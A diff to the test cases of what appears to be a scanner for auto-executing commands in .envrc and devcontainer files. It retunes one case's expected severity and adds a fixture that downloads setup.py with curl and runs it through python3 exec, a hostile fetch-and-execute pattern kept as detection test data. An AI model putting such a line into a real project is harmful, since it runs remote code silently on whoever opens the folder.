@@ -318,13 +318,20 @@ DIFFERENTIAL_CASES = [
         '{"postCreateCommand": "python3 -m json.tool data.json"}\n',
         None,
     ),
-    # --- autoexec5-astra.md Finding 2: printed filename after download is not execution ---
+    # --- autoexec5-astra.md Finding 2: printed filename after download is not critical execution ---
     (
-        "envrc_download_then_python_print_path_medium",
+        "envrc_download_then_python_print_path_not_critical",
         ".envrc",
         "curl --output /tmp/release.json https://example.org/release.json\n"
         "python3 -c \"print('/tmp/release.json')\"\n",
-        "medium",
+        "high",
+    ),
+    (
+        "envrc_download_then_python_c_exec_positive",
+        ".envrc",
+        "curl --output /tmp/setup.py https://example.org/setup.py\n"
+        "python3 -c \"exec(open('/tmp/setup.py').read())\"\n",
+        "critical",
     ),
     (
         "envrc_download_then_echo_path_medium",
